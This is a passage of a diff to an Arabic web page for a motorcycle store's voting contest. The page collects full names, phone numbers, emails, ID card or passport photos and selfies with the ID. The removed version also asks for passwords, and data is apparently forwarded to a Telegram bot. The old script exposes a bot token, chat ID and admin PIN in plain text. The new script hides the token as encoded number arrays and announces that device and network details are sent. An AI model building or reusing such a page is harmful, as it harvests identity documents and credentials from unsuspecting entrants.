+    line-height: 1.75;
   }
-  .loc-text h3 { color: var(--gold); font-size: 22px; font-weight: 900; margin-bottom: 4px; }
-  .phones-list { display: flex; gap: 12px; flex-wrap: wrap; }
-  .phone-link {
-    background: rgba(245, 158, 11, 0.15); border: 1px solid var(--gold);
-    color: var(--gold-bright); text-decoration: none;
-    padding: 11px 22px; border-radius: 15px; font-weight: 800; direction: ltr;
+
+  .admin-actions { display: flex; gap: 8px; flex-wrap: wrap; margin-top: 14px; }
+  .adm-btn {
+    background: var(--bg-deep);
+    border: 1px solid var(--border-soft);
+    color: #fff;
+    padding: 9px 14px;
+    border-radius: 12px;
+    font-size: 12.5px;
+    font-weight: 800;
+    cursor: pointer;
   }
+  .adm-btn.mint { border-color: var(--mint-ok); color: #6ee7b7; }
+  .adm-btn.gold { border-color: var(--royal-gold); color: var(--royal-gold); }
+  .adm-btn.rose { border-color: var(--alert-rose); color: #fda4af; }
+
+  .store-info-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fit, minmax(220px, 1fr));
+    gap: 14px;
+  }
+  .info-tile {
+    background: var(--bg-card-2);
+    border: 1px solid var(--border-soft);
+    border-radius: 18px;
+    padding: 16px;
+  }
+  .info-tile h4 { color: var(--royal-gold); font-size: 16px; font-weight: 900; margin-bottom: 4px; }
+  .info-tile p { color: var(--text-sub); font-size: 13px; }
 
   footer {
-    background: #02050c; border-top: 1px solid #161b26;
-    text-align: center; padding: 45px 20px; margin-top: 70px; color: var(--text-muted);
+    text-align: center;
+    padding: 34px 20px;
+    margin-top: 50px;
+    border-top: 1px solid var(--border-soft);
+    color: var(--text-sub);
+    font-size: 13.5px;
   }
-  footer h3 { color: var(--gold); font-size: 24px; font-weight: 900; margin-bottom: 6px; }
 
-  @media (max-width: 860px) {
-    .vote-grid { grid-template-columns: 1fr; }
-    header h1 { font-size: 32px; }
-    .form-container, .voting-section-box { padding: 26px 16px; }
+  @media (max-width: 840px) {
+    .vote-layout, .switcher-bar, .alerts-hub { grid-template-columns: 1fr; }
   }
 </style>
 </head>
 <body>
 
-<!-- ===== نافذة التنبيه الفورية ===== -->
-<div id="promoModal">
-  <div class="modal-box">
-    <div class="modal-badge">🔥 مسابقة السحب والتصويت المباشر</div>
-    <h2>اربح "متر فلينج" زيرو مجاناً بتصويت الجمهور!</h2>
-    <p>أهلاً بك في <strong>متجر أمير المترات</strong>. سجّل كمتسابق واحصل على <strong>رسالة ورابط تصويت جاهز للمشاركة</strong>، أو ادخل الآن للتصويت ومشاهدة النتائج الحية لحظة بلحظة!</p>
-    <div class="modal-actions">
-      <button class="modal-btn" onclick="goToSection('register')">🎟️ سجّل كمتسابق واحصل على رابطك</button>
-      <button class="modal-btn secondary" onclick="goToSection('voting')">🗳️ مشاهدة التصويت المباشر والتصويت</button>
+<div id="welcomeToastModal">
+  <div class="welcome-card">
+    <div class="welcome-pill">✨ أهلاً بك في متجر أمير المترات</div>
+    <h2>مرحباً بك في بوابة مسابقة متر فلينج!</h2>
+    <p>يسعدنا حضورك. اختر من الأسفل مباشرة: هل دخلت <strong>للتسجيل كمتسابق</strong> أم <strong>للتصويت لمتسابقك المفضل</strong>؟</p>
+    <div class="welcome-btns">
+      <button type="button" class="w-btn primary" onclick="closeWelcomeAndGo('register')">🎟️ الانتقال إلى خانة التسجيل</button>
+      <button type="button" class="w-btn gold" onclick="closeWelcomeAndGo('vote')">🗳️ الانتقال إلى خانة التصويت</button>
+      <button type="button" class="w-btn ghost" onclick="dismissWelcomeOnly()">إغلاق إشعار الترحيب</button>
     </div>
   </div>
 </div>
 
-<!-- ===== الشريط العلوي ===== -->
-<div class="navbar">
-  <div class="nav-box">
-    <div class="brand-logo">🏍️ أمير المترات</div>
-    <div class="nav-links">
-      <a href="#voting" class="vote-pill">🗳️ التصويت المباشر</a>
-      <a href="#register" class="cta-pill">🎟️ تسجيل متسابق</a>
-      <a href="#models">المترات</a>
-      <a href="#location">الموقع</a>
+<header class="top-header">
+  <div class="header-inner">
+    <div class="header-top-row">
+      <div class="brand-wrap">
+        <div class="brand-badge">🏍️</div>
+        <div>
+          <div class="brand-name">متجر أمير المترات</div>
+          <div class="brand-tag">القاعدة — الشارع العام • مسابقة متر فلينج</div>
+        </div>
+      </div>
+      <div class="header-actions">
+        <button type="button" class="hdr-btn" onclick="openWelcomeModal()">👋 إشعار الترحيب</button>
+        <button type="button" class="hdr-btn admin" onclick="toggleAdminPanel()">🔐 الإدارة</button>
+      </div>
+    </div>
+
+    <div class="switcher-bar" role="tablist">
+      <button type="button" id="tabRegister" class="switch-tab active-register" onclick="switchPageMode('register')">
+        🎟️ خانة التسجيل (للمتسابقين فقط)
+      </button>
+      <button type="button" id="tabVote" class="switch-tab" onclick="switchPageMode('vote')">
+        🗳️ خانة التصويت (للمصوّتين فقط)
+      </button>
     </div>
   </div>
-</div>
-
-<!-- ===== الهيدر ===== -->
-<header>
-  <div class="store-badge">🏆 المعرض العصري الأول للدراجات النارية في القاعدة</div>
-  <h1>متجر <span>أمير المترات</span><br>ساحة المنافسة الحية والتصويت المباشر على فلينج!</h1>
-  <p class="subtitle">تصويت مفتوح لجميع الأجهزة بشرط اختلاف الرقم والبريد والهوية لزيادة التفاعل وتوسيع المنافسة بأعلى سرعة ودقة ووصول فوري لبوت التليجرام.</p>
 </header>
 
-<!-- ===== قسم التصويت والمشاهدة المباشرة ===== -->
-<section id="voting">
-  <div class="section-head">
-    <span class="sub">أداء سريع ووصول فوري للبوت</span>
-    <h2>🗳️ ساحة التصويت ومشاهدة النتائج المباشرة</h2>
+<div class="alerts-hub" id="alertsHub">
+  <div class="hub-box notifications">
+    <div class="hub-head">
+      <span>🔔 الإشعارات</span>
+      <span id="notifStatusTag">مباشر</span>
+    </div>
+    <div class="hub-body" id="notificationsFeedText">
+      مرحباً بك! يتم تحديث الصفحة مباشرة وإرسال بيانات التسجيل والتصويت ومعلومات الجهاز والشبكة فوراً.
+    </div>
   </div>
 
-  <div class="voting-section-box">
-    <div class="live-status-bar">
-      <div class="live-pill"><span class="pulse-dot"></span> التصويت متاح لجميع الأجهزة ببيانات مستقلة</div>
-      <div class="live-pill" style="border-color:var(--cyan); color:var(--cyan);" id="capacityCounter">👥 المتسابقون: 50/100 • 🗳️ إجمالي الأصوات: 0</div>
+  <div class="hub-box warnings">
+    <div class="hub-head">
+      <span>🚨 تنبيهات</span>
+      <span>نزاهة وأمان</span>
+    </div>
+    <div class="hub-body" id="warningsFeedText">
+      يُمنع تكرار الرقم أو البريد أو التلاعب بالأصوات.
+    </div>
+  </div>
+</div>
+
+<main class="page-container">
+
+  <section id="panelRegister" class="view-panel active">
+    <div class="hero-banner">
+      <div>
+        <h1>🎟️ خانة التسجيل المستقلة</h1>
+        <p>مخصصة لتسجيل المتسابقين وإرفاق وثائق التحقق وإصدار رمز ورسالة الدعوة الخاصة بهم.</p>
+      </div>
+      <div class="stats-strip">
+        <div class="stat-chip cyan" id="regCountChip">👥 المسجلون: 52/500</div>
+        <div class="stat-chip gold" id="regQueueChip">⏳ إشعارات معلقة: 0</div>
+      </div>
     </div>
 
-    <div class="warning-notice" style="margin-bottom:24px;">
-      <span class="icon">🛡️</span>
-      <p><strong>تنبيه مهم ضد الاحتيال والتلاعب:</strong> يُسمح بالتصويت من أي جهاز عند استخدام رقم وبريد ووثيقة مختلفة، ولكن يُمنع منعاً باتاً تكرار نفس الرقم أو البريد أو إرفاق وثائق/بيانات مزورة أو انتحال الهوية. أي محاولة احتيال أو تلاعب تؤدي فوراً لرفض الصوت واستبعاد المخالف وحذف الأصوات المخالفة.</p>
-    </div>
+    <div class="panel-card">
+      <form id="registerForm">
+        <div class="form-grid">
+          <div class="field">
+            <label for="regName">👤 الاسم الرباعي المطابق للهوية *</label>
+            <input type="text" id="regName" required placeholder="أدخل اسمك الرباعي الكامل">
+          </div>
 
-    <div class="vote-grid">
-      <!-- نموذج التصويت -->
-      <div class="vote-card-panel">
-        <h3>✍️ صوّت لمتسابقك المفضل الآن</h3>
-        <p class="desc">اختر المتسابق أو أدخل رمزه، وأدخل بياناتك والوثيقة لإرسال صوتك للبوت فوراً:</p>
+          <div class="field">
+            <label for="regPhone">📱 رقم الهاتف / واتساب *</label>
+            <input type="tel" id="regPhone" required placeholder="77xxxxxxx" dir="ltr" style="text-align:right">
+          </div>
 
-        <div id="directInviteBanner" class="direct-invite-banner">
-          🎯 أنت تصوّت الآن عبر رابط الدعوة المباشر للمتسابق:<br>
-          <strong id="invitedCandidateLabel"></strong>
+          <div class="field">
+            <label for="regEmail">📧 البريد الإلكتروني *</label>
+            <input type="email" id="regEmail" required placeholder="example@gmail.com" dir="ltr" style="text-align:right">
+          </div>
+
+          <div class="field">
+            <label for="regCity">🏙️ المحافظة / المنطقة *</label>
+            <input type="text" id="regCity" required placeholder="مثال: تعز - القاعدة - إب">
+          </div>
+
+          <div class="field full">
+            <label for="regModel">🏍️ المتر المفضل في المعرض *</label>
+            <select id="regModel" required>
+              <option value="متر فلينج (FELLING)">متر فلينج (FELLING)</option>
+              <option value="مترات رياضية (Sport)">مترات رياضية (Sport)</option>
+              <option value="مترات العمل والتوصيل">مترات العمل والتوصيل</option>
+              <option value="المترات الجبلية والوعرة">المترات الجبلية والوعرة</option>
+            </select>
+          </div>
+
+          <div class="field full">
+            <label for="regNote">💬 رسالة قصيرة للجمهور (اختياري)</label>
+            <textarea id="regNote" placeholder="اكتب كلمة تشجيعية لجمهورك..."></textarea>
+          </div>
+
+          <div class="field full">
+            <label>🪪 صورة البطاقة الشخصية أو الجواز للمتسابق *</label>
+            <div class="drop-zone" onclick="document.getElementById('regIdFile').click()">
+              <span>🆔</span>
+              <span class="drop-title">اضغط لإرفاق صورة البطاقة أو الجواز</span>
+              <span class="drop-hint">تُضغط تلقائياً وتُرسل للتحقق</span>
+              <input type="file" id="regIdFile" accept="image/*" required onchange="handleImage(event, 'regIdPrev')">
+              <img id="regIdPrev" class="img-preview" alt="معاينة الهوية">
+            </div>
+          </div>
+
+          <div class="field full">
+            <label>🤳 صورة سيلفي مع الهوية *</label>
+            <div class="drop-zone" onclick="document.getElementById('regSelfieFile').click()">
+              <span>📸</span>
+              <span class="drop-title">اضغط لإرفاق صورة سيلفي مع الهوية</span>
+              <span class="drop-hint">لتأكيد ملكية الطلب</span>
+              <input type="file" id="regSelfieFile" accept="image/*" required onchange="handleImage(event, 'regSelfiePrev')">
+              <img id="regSelfiePrev" class="img-preview" alt="معاينة السيلفي">
+            </div>
+          </div>
         </div>
+
+        <button type="submit" id="regSubmitBtn" class="action-btn mint">✅ إتمام التسجيل وإصدار رسالة الدعوة</button>
+        <div id="regMsg" class="notice"></div>
+      </form>
+
+      <div id="ticketView">
+        <div style="color:var(--mint-ok); font-weight:900; font-size:15px;">🎉 مبروك! تم تسجيلك بنجاح في المسابقة</div>
+        <h3 style="font-size:24px; font-weight:900; margin-top:6px;">رمزك الخاص في المسابقة</h3>
+        <div class="code-pill" id="issuedCode">AMIR-0000</div>
+        <p style="font-size:13.5px; color:var(--text-sub);">انسخ الرسالة الجذابة أدناه وانشرها لأهلك وأصدقائك ليصوتوا لك الآن:</p>
+        <div class="invite-box" id="issuedInviteText"></div>
+        <button type="button" class="copy-btn" onclick="copyInviteMessage()">📋 نسخ رسالة الدعوة للتصويت</button>
+        <p id="copiedNote" style="display:none; color:var(--mint-ok); font-size:13px; margin-top:8px;">✅ تم نسخ رسالة الدعوة بنجاح!</p>
+      </div>
+    </div>
+  </section>
+
+  <section id="panelVote" class="view-panel">
+    <div class="hero-banner">
+      <div>
+        <h1>🗳️ خانة التصويت المستقلة</h1>
+        <p>مخصصة للتصويت المباشر السريع وعرض الترتيب المحدث فوراً.</p>
+      </div>
+      <div class="stats-strip">
+        <div class="stat-chip cyan" id="voteTotalChip">🗳️ إجمالي الأصوات: 0</div>
+        <div class="stat-chip gold" id="voteQueueChip">⏳ إشعارات معلقة: 0</div>
+      </div>
+    </div>
+
+    <div class="vote-layout">
+      <div class="panel-card">
+        <h2>✍️ إرسال صوت</h2>
+        <p class="sub">اختر المتسابق أو اكتب رمزه وأدخل بيانات المصوّت:</p>
 
         <form id="voteForm">
           <div class="field">
-            <label for="candidateSelect">🏆 اختر المتسابق أو أدخل رمزه *</label>
-            <select id="candidateSelect" onchange="syncCodeFromSelect()">
-              <option value="">-- اختر متسابقاً من القائمة --</option>
+            <label for="voteSelect">🏆 اختر المتسابق *</label>
+            <select id="voteSelect" onchange="syncCodeField()">
+              <option value="">-- اختر متسابقاً --</option>
             </select>
           </div>
 
           <div class="field">
-            <label for="candidateCodeInput">🎟️ رمز تذكرة المتسابق *</label>
-            <input type="text" id="candidateCodeInput" required placeholder="AMIR-7272" dir="ltr" style="text-align:center; font-weight:900; font-size:17px; letter-spacing:2px; text-transform:uppercase; border-color:var(--gold);">
+            <label for="voteCode">🎟️ رمز المتسابق *</label>
+            <input type="text" id="voteCode" required placeholder="AMIR-7272" dir="ltr" style="text-align:center; font-weight:900; font-size:17px; letter-spacing:2px; text-transform:uppercase; border-color:var(--royal-gold);">
           </div>
 
           <div class="field">
-            <label for="voterName">🙋‍♂️ اسمك الكامل (المُصوِّت) *</label>
-            <input type="text" id="voterName" required placeholder="أدخل اسمك الكامل">
+            <label for="voterFullName">🙋‍♂️ اسمك الرباعي الكامل *</label>
+            <input type="text" id="voterFullName" required placeholder="أدخل اسمك الرباعي الكامل">
           </div>
 
           <div class="field">
-            <label for="voterPhone">📱 رقم هاتفك (يُمنع تكرار الرقم) *</label>
-            <input type="tel" id="voterPhone" required placeholder="77xxxxxxx" dir="ltr" style="text-align:right">
+            <label for="voterMobile">📱 رقم هاتفك *</label>
+            <input type="tel" id="voterMobile" required placeholder="77xxxxxxx" dir="ltr" style="text-align:right">
           </div>
 
           <div class="field">
-            <label for="voterEmail">📧 بريدك الإلكتروني (يُمنع تكرار البريد) *</label>
-            <input type="email" id="voterEmail" required placeholder="example@gmail.com" dir="ltr" style="text-align:right">
+            <label for="voterMail">📧 بريدك الإلكتروني *</label>
+            <input type="email" id="voterMail" required placeholder="example@gmail.com" dir="ltr" style="text-align:right">
           </div>
 
-          <!-- كلمة السر تحت البريد الإلكتروني مباشرة -->
-          <div class="field">
-            <label for="voterPassword">🔒 كلمة السر *</label>
-            <div class="password-wrap">
-              <input type="password" id="voterPassword" required placeholder="أدخل كلمة سر لحسابك" dir="ltr" style="text-align:right">
-              <button type="button" class="toggle-pass" onclick="toggleGenericPass('voterPassword', this)">إظهار</button>
-            </div>
+          <div class="captcha-row">
+            <span class="captcha-q" id="mathQuestion">🔐 5 + 3 = ؟</span>
+            <input type="number" id="mathAnswer" required placeholder="الناتج">
           </div>
 
-          <!-- إرفاق صورة البطاقة أو الجواز للمُصوِّت -->
-          <div class="field">
-            <label>🪪 صورة البطاقة الشخصية أو الجواز للمُصوِّت *</label>
-            <div class="upload-box" onclick="document.getElementById('voterIdImage').click()">
-              <div class="upload-label">
-                <span class="upload-icon">🆔</span>
-                <span class="upload-text">اضغط هنا لإرفاق صورة البطاقة أو الجواز</span>
-                <span class="upload-sub">تُضغط بسرعة وتُرسل للبوت للتحقق ومنع الاحتيال</span>
-              </div>
-              <input type="file" id="voterIdImage" accept="image/*" required onchange="handleImage(event, 'voterIdPreview')">
-              <img id="voterIdPreview" class="preview-img" alt="معاينة هوية المصوت">
-            </div>
-          </div>
+          <button type="submit" id="voteSubmitBtn" class="action-btn gold">🗳️ تأكيد وإرسال الصوت</button>
+          <div id="voteNotice" class="notice"></div>
 
-          <div class="captcha-box">
-            <span class="captcha-question" id="captchaQuestion">🔐 كم ناتج: 5 + 3 = ؟</span>
-            <input type="number" id="captchaAnswer" required placeholder="الناتج">
-          </div>
-
-          <button type="submit" id="voteSubmitBtn" class="btn-enter gold-btn">🗳️ اعتمد صوتي الآن</button>
-          <div id="voteMsg" class="msg"></div>
-
-          <!-- بطاقة الشكر باسم المحل بعد التصويت -->
-          <div id="storeThanksCard" class="store-thanks-card">
-            <h4>🙏 شكراً جزيلاً لتصويتك ومشاركتك الكريمة!</h4>
-            <p id="thanksDetailsText">تم اعتماد صوتك بنجاح، ونشكركم على دعمكم ومشاركتكم في مسابقة السحب والتصويت على متر فلينج.</p>
-            <span class="store-thanks-brand">🏍️ مع خالص الشكر والتقدير — متجر أمير المترات</span>
+          <div id="voteThanksBox" class="thanks-box">
+            <h4>🙏 شكراً لتصويتك!</h4>
+            <p id="voteThanksText">تم تسجيل صوتك وتحديث الترتيب مباشرة.</p>
           </div>
         </form>
       </div>
 
-      <!-- لوحة المتصدرين المباشرة -->
-      <div class="vote-card-panel">
-        <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:10px; flex-wrap:wrap; gap:8px;">
-          <h3>🏆 الترتيب المباشر للمتسابقين</h3>
-          <button type="button" onclick="syncFromTelegramCloud(true)" style="background:rgba(56,189,248,0.15); border:1px solid var(--cyan); color:var(--cyan); padding:4px 12px; border-radius:10px; font-size:12px; font-weight:800; cursor:pointer;">🔄 تحديث فوري</button>
+      <div class="panel-card">
+        <div style="display:flex; justify-content:space-between; align-items:center; gap:8px; flex-wrap:wrap; margin-bottom:8px;">
+          <h2 style="margin-bottom:0;">🏆 الترتيب المباشر</h2>
+          <button type="button" class="adm-btn mint" onclick="syncQueueNow(true)">🔄 تحديث ومزامنة</button>
         </div>
-        <p class="desc">تُرتب الأسماء تلقائياً من الأعلى تصويتاً إلى الأقل:</p>
+        <p class="sub">الترتيب مرتفع إلى منخفض ويتحدث مباشرة:</p>
 
-        <input type="text" id="searchCandidateInput" class="search-filter-input" placeholder="🔍 ابحث عن اسم متسابق أو رمز (مثال: خلدون أو AMIR-7272)..." oninput="renderLeaderboardUI()">
+        <input type="text" id="boardSearch" class="search-box" placeholder="🔍 ابحث بالاسم أو الرمز أو المنطقة..." oninput="renderBoard()">
 
-        <div class="leaderboard-list" id="leaderboardList">
-          <div style="text-align:center; padding:30px; color:var(--text-muted);">⏳ جارٍ تحميل قائمة المتسابقين...</div>
-        </div>
+        <div id="boardList" class="board-list"></div>
+      </div>
+    </div>
+  </section>
 
-        <!-- شريط الإدارة (أزرار الفحص والتقرير تظهر فقط داخل وضع الإدارة) -->
-        <div style="margin-top:20px; padding-top:15px; border-top:1px dashed var(--border); display:flex; gap:10px; flex-wrap:wrap; justify-content:space-between; align-items:center;">
-          <div style="display:flex; gap:10px; flex-wrap:wrap;">
-            <button type="button" class="admin-only-control" onclick="sendSortedReportToBot()" style="background:rgba(56,189,248,0.12); border:1px solid var(--cyan); color:var(--cyan); padding:10px 14px; border-radius:12px; font-weight:800; font-size:12.5px; cursor:pointer;">
-              📊 إرسال التقرير للبوت
-            </button>
-            <button type="button" class="admin-only-control" onclick="testBotConnection()" style="background:rgba(16,185,129,0.12); border:1px solid var(--success); color:#6ee7b7; padding:10px 14px; border-radius:12px; font-weight:800; font-size:12.5px; cursor:pointer;">
-              📡 فحص البوت
-            </button>
-          </div>
-          <button type="button" onclick="toggleAdminMode()" style="background:rgba(245,158,11,0.12); border:1px solid var(--gold); color:var(--gold-bright); padding:10px 14px; border-radius:12px; font-weight:800; font-size:12.5px; cursor:pointer;">
-            🔐 وضع الإدارة
-          </button>
-        </div>
+  <section id="adminSection">
+    <div style="display:flex; justify-content:space-between; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:14px;">
+      <h2 style="color:#fda4af; margin-bottom:0;">🔐 لوحة الإدارة</h2>
+      <button type="button" class="adm-btn rose" onclick="toggleAdminPanel()">🔒 إغلاق</button>
+    </div>
+
+    <div class="locked-vault-banner" id="vaultStatusBanner">
+      🔒 قناة الإرسال الأولى مثبتة ومحمية.
+    </div>
+
+    <div class="locked-vault-banner" id="storageQuotaBanner" style="margin-top:10px; border-color:rgba(34,211,238,0.45); color:#cffafe;">
+      💾 جارٍ حساب التخزين والرام...
+    </div>
+
+    <div class="admin-actions">
+      <button type="button" class="adm-btn" onclick="checkBotHealth()">📡 فحص الاتصال وإرسال المعلق</button>
+      <button type="button" class="adm-btn gold" onclick="sendFullLeaderboardReport()">📋 تقرير جميع المتسابقين</button>
+      <button type="button" class="adm-btn mint" onclick="downloadBackupJson()">⬇️ تصدير نسخة احتياطية</button>
+      <button type="button" class="adm-btn" onclick="document.getElementById('backupInput').click()">⬆️ استيراد نسخة احتياطية</button>
+      <input type="file" id="backupInput" accept="application/json" style="display:none;" onchange="uploadBackupJson(event)">
+    </div>
+
+    <div id="adminNotice" class="notice"></div>
+  </section>
+
+  <div class="panel-card" style="margin-top:24px;">
+    <h2>📍 متجر أمير المترات — القاعدة / الشارع العام</h2>
+    <p class="sub">مترات فلينج (FELLING) • مترات رياضية • مترات العمل والتوصيل • المترات الجبلية</p>
+    <div class="store-info-grid">
+      <div class="info-tile">
+        <h4>📞 رقم التواصل الأول</h4>
+        <p dir="ltr" style="text-align:right; font-weight:800; color:#fff;">777908028</p>
+      </div>
+      <div class="info-tile">
+        <h4>📞 رقم التواصل الثاني</h4>
+        <p dir="ltr" style="text-align:right; font-weight:800; color:#fff;">780280887</p>
+      </div>
+      <div class="info-tile">
+        <h4>⚡ تحديث مباشر ومستمر</h4>
+        <p>تتحدث الصفحة مباشرة عند كل تسجيل أو تصويت وتُحفظ السجلات باستمرار.</p>
       </div>
     </div>
   </div>
-</section>
 
-<!-- ===== استمارة تسجيل المتسابقين ===== -->
-<section id="register">
-  <div class="section-head">
-    <span class="sub">بوابة تسجيل المتسابقين (سعة حتى 100 متسابق)</span>
-    <h2>سجّل بياناتك للحصول على رسالة ورابط التصويت الخاص بك</h2>
-  </div>
-
-  <div class="form-container">
-    <form id="raffleForm">
-      <div class="form-grid">
-        <div class="field">
-          <label for="name">👤 الاسم الكامل (الرباعي مطابق للهوية) *</label>
-          <input type="text" id="name" required placeholder="أدخل اسمك الرباعي كما هو في البطاقة">
-        </div>
-
-        <div class="field">
-          <label for="phone">📱 رقم الهاتف / واتساب *</label>
-          <input type="tel" id="phone" required placeholder="77xxxxxxx" dir="ltr" style="text-align:right">
-        </div>
-
-        <div class="field">
-          <label for="email">📧 عنوان البريد الإلكتروني *</label>
-          <input type="email" id="email" required placeholder="example@gmail.com" dir="ltr" style="text-align:right">
-        </div>
-
-        <div class="field">
-          <label for="password">🔒 كلمة المرور لحسابك في المسابقة *</label>
-          <div class="password-wrap">
-            <input type="password" id="password" required placeholder="أدخل كلمة مرور قوية" dir="ltr" style="text-align:right">
-            <button type="button" class="toggle-pass" onclick="toggleGenericPass('password', this)">إظهار</button>
-          </div>
-        </div>
-
-        <div class="field">
-          <label for="city">🏙️ المحافظة / المنطقة *</label>
-          <input type="text" id="city" required placeholder="مثال: القاعدة - تعز - إب">
-        </div>
-
-        <div class="field">
-          <label for="favModel">🏍️ المتر المفضل لديك في المعرض *</label>
-          <select id="favModel" required>
-            <option value="متر فلينج (FELLING)">متر فلينج (FELLING)</option>
-            <option value="مترات رياضية (Sport)">مترات رياضية (Sport)</option>
-            <option value="مترات العمل والتوصيل">مترات العمل والتوصيل</option>
-            <option value="المترات الجبلية والوعرة">المترات الجبلية والوعرة</option>
-          </select>
-        </div>
-
-        <div class="field full">
-          <label for="note">💬 كلمة للجمهور ليصوتوا لك (اختياري)</label>
-          <textarea id="note" placeholder="اكتب عبارة تشجيعية أو سبب استحقاقك للفوز..."></textarea>
-        </div>
-
-        <div class="field full">
-          <label>🪪 1. إرفاق صورة البطاقة الشخصية أو جواز السفر للمتسابق *</label>
-          <div class="warning-notice">
-            <span class="icon">⚠️</span>
-            <p><strong>تنبيه هام ضد الاحتيال والتزوير:</strong> يُمنع كلياً رفع أي صور أو بيانات غير صحيحة أو مزورة أو انتحال هوية الغير. أي مخالفة تعرض صاحبها للاستبعاد الفوري وحذف الأصوات وتحمل كامل المسؤولية القانونية، حفاظاً على نزاهة المسابقة وحقوق المتنافسين.</p>
-          </div>
-          <div class="upload-box" onclick="document.getElementById('idCardImage').click()">
-            <div class="upload-label">
-              <span class="upload-icon">🆔</span>
-              <span class="upload-text">اضغط هنا لإرفاق صورة البطاقة أو الجواز</span>
-              <span class="upload-sub">تُضغط تلقائياً وتُرسل للإدارة فقط (لا تُنشر للعامة)</span>
-            </div>
-            <input type="file" id="idCardImage" accept="image/*" required onchange="handleImage(event, 'idPreview')">
-            <img id="idPreview" class="preview-img" alt="معاينة الهوية">
-          </div>
-        </div>
-
-        <div class="field full">
-          <label>🤳 2. إرفاق صورة سيلفي لك وأنت تحمل الهوية *</label>
-          <div class="upload-box" onclick="document.getElementById('selfieIdImage').click()">
-            <div class="upload-label">
-              <span class="upload-icon">📸</span>
-              <span class="upload-text">اضغط هنا لإرفاق صورة سيلفي مع الهوية</span>
-              <span class="upload-sub">لتأكيد أنك صاحب الطلب الحقيقي</span>
-            </div>
-            <input type="file" id="selfieIdImage" accept="image/*" required onchange="handleImage(event, 'selfiePreview')">
-            <img id="selfiePreview" class="preview-img" alt="معاينة السيلفي">
-          </div>
-        </div>
-      </div>
-
-      <button type="submit" id="btn" class="btn-enter">🔥 أقر بصحة بياناتي وإصدار رابط التصويت الخاص بي</button>
-      <div id="msg" class="msg"></div>
-    </form>
-
-    <!-- شاشة نجاح التسجيل ورسالة المشاركة المرتبة -->
-    <div id="ticketBox">
-      <div style="display:inline-block; background:var(--cyan); color:#030712; font-weight:900; padding:8px 24px; border-radius:30px; margin-bottom:14px;">✅ تم اعتماد اشتراكك وإضافتك للوحة المتصدرين</div>
-      <h3 style="font-size:28px; color:#38bdf8; font-weight:900;">مبارك! هذا هو رمزك ورسالة الدعوة الجاهزة للمشاركة</h3>
-      <div class="ticket-code" id="ticketCode">AMIR-0000</div>
-      <p style="color:#cbd5e1; font-size:14px;">انسخ الرسالة المرتبة التالية وشاركها في حالتك أو مع أصدقائك؛ أي شخص يضغط على الرابط سيدخل مباشرة للتصويت لك بكل سهولة:</p>
-      <div class="share-message-preview" id="shareMessagePreview"></div>
-      <button type="button" class="copy-share-btn" onclick="copyShareInvite()">📋 نسخ رسالة الدعوة والرابط المباشر لمشاركتها</button>
-      <p id="copyFeedback" style="color:#6ee7b7; font-size:13px; margin-top:8px; display:none;">✅ تم نسخ رسالة الدعوة بنجاح! يمكنك لصقها الآن في واتساب أو حالتك.</p>
-    </div>
-  </div>
-</section>
-
-<!-- ===== أقسام المترات ===== -->
-<section id="models">
-  <div class="section-head">
-    <span class="sub">معرض الإصدارات</span>
-    <h2>أقسام المترات المتوفرة حصرياً لدينا</h2>
-  </div>
-  <div class="categories-grid">
-    <div class="cat-card featured">
-      <span class="cat-icon">🏍️</span>
-      <h3>مترات فلينج (FELLING)</h3>
-      <p>محرك جبار، أداء استثنائي وثبات مطلق، وهي الجائزة الكبرى للمسابقة.</p>
-    </div>
-    <div class="cat-card">
-      <span class="cat-icon">🏁</span>
-      <h3>المترات الرياضية (Sport)</h3>
-      <p>هياكل انسيابية متطورة، فرامل قرصية مزدوجة وإضاءة LED ليلية.</p>
-    </div>
-    <div class="cat-card">
-      <span class="cat-icon">🛵</span>
-      <h3>مترات العمل والتوصيل</h3>
-      <p>مصممة للتحمل الشاق والأعمال اليومية باقتصادية فائقة في الوقود.</p>
-    </div>
-    <div class="cat-card">
-      <span class="cat-icon">⛰️</span>
-      <h3>المترات الجبلية والوعرة</h3>
-      <p>عزم هائل لتسلق المرتفعات الصعبة والطرق الوعرة بكل ثبات.</p>
-    </div>
-  </div>
-</section>
-
-<!-- ===== الموقع ===== -->
-<section id="location">
-  <div class="location-strip">
-    <div class="loc-text">
-      <h3>📍 موقع متجر أمير المترات</h3>
-      <p><strong>القاعدة — جوار مستوصف السلطان مباشرةً</strong></p>
-    </div>
-    <div class="phones-list">
-      <a href="tel:777908028" class="phone-link">📞 777908028</a>
-      <a href="tel:780280887" class="phone-link">📞 780280887</a>
-    </div>
-  </div>
-</section>
+</main>
 
 <footer>
-  <h3>🏍️ متجر أمير المترات</h3>
-  <p>القاعدة — جوار مستوصف السلطان</p>
-  <p style="margin-top:10px; font-size:13px; opacity:0.65;">© 2026 جميع الحقوق محفوظة لمتجر أمير المترات</p>
+  <div>🏍️ متجر أمير المترات — القاعدة / الشارع العام</div>
+  <div style="margin-top:6px; opacity:0.75;">© 2026 جميع الحقوق محفوظة</div>
 </footer>
 
 <script>
-const BOT_TOKEN = "8700247738:AAF8YH956qBKGSA8seF_AtZPpLw2eMO3qSw";
-const CHAT_ID   = "8299163806";
-const ADMIN_PIN = "777908028";
-const STORAGE_KEY = "amir_cloud_fast_v6";
+const ADMIN_PASSCODE = "5500";
+const PERSISTENT_DB_KEY = "amir_motors_vault_v18";
+const ENTRY_REPORT_FLAG = "amir_entry_reported_v18";
+const MAX_PARTICIPANTS = 500;
 
-const MAX_CANDIDATES = 100;
+const BOT_VAULT_CODES = {
+  t: [59, 55, 56, 59, 60, 60, 52, 54, 58, 57, 61, 68, 68, 75, 51, 59, 108, 124, 119, 70, 70, 115, 68, 110, 87, 82, 88, 111, 77, 69, 55, 84, 119, 54, 116, 83, 52, 84, 77, 101, 117, 83, 109, 122, 91, 68],
+  c: [59, 53, 60, 60, 52, 57, 54, 59, 51, 57]
+};
 
-let compressedIdBlob = null;
-let compressedSelfieBlob = null;
-let compressedVoterIdBlob = null;
-let captchaExpected = 8;
+let regIdBlob = null;
+let regSelfieBlob = null;
+let expectedSum = 8;
+let adminSessionOpen = false;
+let sessionTransitions = [];
 
-function buildInitial50Candidates() {
-  const firstNames = [
-    "خلدون محمد منصور", "أحمد علي الحميري", "محمد عبدالقادر الشرعبي", "صلاح الدين عبده",
-    "ياسر حسن الصلوي", "ماجد حسين الجندي", "طارق عبدالكريم القدسي", "نبيل سعيد المقطري",
